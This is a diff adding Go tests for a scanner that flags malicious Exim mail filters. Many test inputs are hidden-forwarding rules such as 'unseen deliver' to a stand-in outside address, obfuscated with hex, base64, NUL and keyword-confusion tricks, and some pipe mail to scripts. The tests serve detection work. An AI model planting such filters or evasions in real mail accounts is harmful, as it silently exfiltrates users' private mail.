@@ -1,0 +1,131 @@
+package checks
+
+import (
+	"strings"
+	"testing"
+
+	"github.com/pidginhost/csm/internal/alert"
+)
+
+// Exim (exim -bf) delivers or pipes for each of these.
+func TestEximFilterHiddenDestinationsAreReported(t *testing.T) {
+	mb := filterMailbox{localPart: "bob", domain: "example.com"}
+	local := map[string]bool{"example.com": true}
+	const (
+		exfil   = "email_filter_exfil"
+		pipe    = "email_filter_pipe"
+		deliver = "unseen deliver evil@drop.example"
+	)
+	for name, tc := range map[string]struct{ script, check string }{
+		"plain":            {`unseen deliver "evil@drop.example"`, exfil},
+		"hex":              {`unseen deliver "evil\x40drop.example"`, exfil},
+		"octal":            {`unseen deliver "evil\100drop.example"`, exfil},
+		"second pass":      {`unseen deliver "evil\\x40drop.example"`, exfil},
+		"literal marks":    {`unseen deliver "evil\\N@\\Ndrop.example"`, exfil},
+		"bareword":         {`unseen deliver evil\x40drop.example`, exfil},
+		"base64 expand":    {`unseen deliver "${base64d:ZXZpbEBkcm9wLmV4YW1wbGU=}"`, exfil},
+		"operator expand":  {`unseen deliver "${tr{evil#drop.example}{#}{\\x40}}"`, exfil},
+		"header expand":    {`unseen deliver "$h_x-to:"`, exfil},
+		"expand and local": {`unseen deliver "$h_x-to:(@example.com"`, exfil},
+		"comment before":   {`unseen deliver (c)evil@drop.example`, exfil},
+		"comment after":    {`unseen deliver "evil@drop.example (@example.com"`, exfil},
+		"nul escape":       {`unseen deliver "evil@drop.example\0@example.com"`, exfil},
+		"nul second pass":  {`unseen deliver "evil@drop.example\\0@example.com"`, exfil},
+		"nul in file":      {"unseen deliver evil@drop.example\x00@example.com", exfil},
+		"joined lines":     {"unseen deliver \"ev\\ \n  il@drop.example\"", exfil},
+		"vertical tab":     {"unseen\vdeliver\fevil@drop.example", exfil},
+		"hash deliver":     {`if a#b is a#b then ` + deliver + ` endif`, exfil},
+		"hash pipe":        {`if a#b is a#b then pipe "/home/u/x.sh" endif`, pipe},
+		"quote in a word":  {`if a"b is a"b then ` + deliver + ` endif`, exfil},
+		"then as text":     {`if $h_subject: is then then ` + deliver + ` endif`, exfil},
+		"is as text":       {`if hi contains is then ` + deliver + ` endif`, exfil},
+		"is, is as text":   {`if hi is Is then ` + deliver + ` endif`, exfil},
+		"alias as text":    {`if personal alias then then ` + deliver + ` endif`, exfil},
+		"if as an address": {`if foranyaddress if (a is a) then ` + deliver + ` endif`, exfil},
+		"no spaces":        {`if(a is a)then ` + deliver + ` endif`, exfil},
+		"if as a subject":  {`mail to bob@example.com subject if text hello ` + deliver, exfil},
+		"if as a file":     {`mail expand file if return message ` + deliver, exfil},
+		"if as a log line": {`testprint if ` + deliver, exfil},
+		"if as a charset":  {`headers charset if ` + deliver, exfil},
+		"if in a failure":  {`if a is b then fail text if endif ` + deliver, exfil},
+		"if as a folder":   {`if a is a then save then else save if endif ` + deliver, exfil},
+		"split in a word":  {`pipe /home/u/x(1).sh`, pipe},
+	} {
+		t.Run(name, func(t *testing.T) {
+			got := scoreFilterRules(mustParseEximFilter(t, "# Exim filter\n"+tc.script+"\n"), mb, local, nil)
+			for _, f := range got {
+				if f.check == tc.check {
+					return
+				}
+			}
+			t.Fatalf("findings = %+v, want %s", got, tc.check)
+		})
+	}
+	for name, script := range map[string]string{
+		"local part":     `unseen deliver "$local_part"`,
+		"own domain":     `unseen deliver "$local_part@$domain"`,
+		"braces":         `unseen deliver "${lc:$local_part}@${domain}"`,
+		"local suffix":   `unseen deliver "${local_part}-archive"`,
+		"cPanel folder":  `deliver "\"$local_part+Junk\"@$domain"`,
+		"own comment":    `unseen deliver "bob@example.com (Bob)"`,
+		"real comment":   "# deliver evil@drop.example\nsave \"$home/mail/x\" # pipe \"/x\"",
+		"autoresponder":  `pipe "/usr/local/cpanel/bin/autorespond bob@example.com /home/u/.autorespond"`,
+		"cPanel failure": `if $h_subject: contains "deliver" then fail text "unseen deliver evil@drop.example" endif`,
+		"vacation":       `if personal then mail to $reply_address subject "Re: $h_subject:" text "deliver \"evil@drop.example\"" once $home/.v endif`,
+	} {
+		t.Run("quiet "+name, func(t *testing.T) {
+			if got := scoreFilterRules(mustParseEximFilter(t, script), mb, local, nil); len(got) != 0 {
+				t.Fatalf("findings = %+v", got)
+			}
+		})
+	}
+}
+
+// "unseen" belongs to the next command only, so this deliver keeps no copy.
+func TestEximUnseenDoesNotOutliveItsCommand(t *testing.T) {
+	got := scoreFilterRules(mustParseEximFilter(t, `unseen testprint "x" deliver "evil@drop.example"`), filterMailbox{localPart: "bob", domain: "example.com"}, nil, nil)
+	if len(got) != 1 || got[0].retainsLocalCopy {
+		t.Fatalf("findings = %+v", got)
+	}
+}
+
+func TestEximFilterReadsEscapedDiscard(t *testing.T) {
+	got := scoreFilterRules(mustParseEximFilter(t, `deliver "evil@drop.example" save "\x2fdev\\x2fnull"`), filterMailbox{localPart: "bob", domain: "example.com"}, nil, nil)
+	if len(got) != 1 || got[0].retainsLocalCopy || !strings.Contains(got[0].reason, "discards the local copy") {
+		t.Fatalf("findings = %+v", got)
+	}
+}
+
+// Two owners with one template do not share an address, and a listed
+// expression proves nothing about where mail goes.
+func TestUnresolvedDestinationIsNotACampaign(t *testing.T) {
+	const script = `unseen deliver "$h_x-to:"`
+	var all []mailFilterPending
+	for _, user := range []string{"alice", "bob"} {
+		mb := filterMailbox{localPart: user, domain: "example.com"}
+		rules := mustParseEximFilter(t, script)
+		all = append(all, mailFilterPendings("/home/u/etc/example.com/"+user+"/filter", mb, rules, nil, []string{user + "@example.com: $h_x-to:"}, false, mailFilterMechanismExim)...)
+	}
+	applyMailFilterCorroboration(all)
+	if len(all) != 2 {
+		t.Fatalf("pending = %+v", all)
+	}
+	for _, p := range all {
+		if p.finding.Severity != alert.Warning || strings.Contains(p.finding.Details, "Cross-account") {
+			t.Errorf("finding = %+v", p.finding)
+		}
+		if MailFilterDestination(p.finding) != "$h_x-to:" || !strings.Contains(p.finding.Message, "only known at delivery") {
+			t.Errorf("finding does not name the expression: %+v", p.finding)
+		}
+	}
+}
+
+func TestEximEscapesCannotAddDetailLines(t *testing.T) {
+	mb := filterMailbox{localPart: "bob", domain: "example.com"}
+	rules := mustParseEximFilter(t, `deliver "evil@drop.example (\nDestination: x@example.net)" pipe "/x\nDestination: y"`)
+	for _, p := range mailFilterPendings("/f", mb, rules, nil, nil, true, mailFilterMechanismExim) {
+		if strings.Contains(p.finding.Details, "\nDestination: x@") || strings.Contains(p.finding.Details+p.finding.Message, "\nDestination: y") {
+			t.Errorf("finding = %+v", p.finding)
+		}
+	}
+}
